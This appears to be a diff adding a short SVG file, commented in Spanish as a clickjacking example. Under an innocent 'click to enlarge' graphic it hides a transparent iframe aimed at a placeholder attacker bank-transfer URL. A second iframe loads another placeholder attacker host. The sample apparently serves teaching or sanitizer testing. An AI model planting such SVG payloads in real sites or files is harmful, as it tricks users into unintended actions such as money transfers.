@@ -1,0 +1,9 @@
+<!-- Clickjacking: un iframe transparente de otra web encima del dibujo, para que el clic caiga en un botón suyo -->
+<svg xmlns="http://www.w3.org/2000/svg" width="40" height="20" viewBox="0 0 40 20">
+<rect id="dibujo" width="40" height="20" fill="#2f5d46"/>
+<text x="2" y="12">Pulsa para ampliar</text>
+<foreignObject x="0" y="0" width="40" height="20">
+    <iframe xmlns="http://www.w3.org/1999/xhtml" src="https://banco.atacante.ejemplo/transferir?a=atacante" style="opacity:0; width:100%; height:100%"/>
+</foreignObject>
+<iframe src="https://atacante.ejemplo/" width="40" height="20"/>
+</svg>
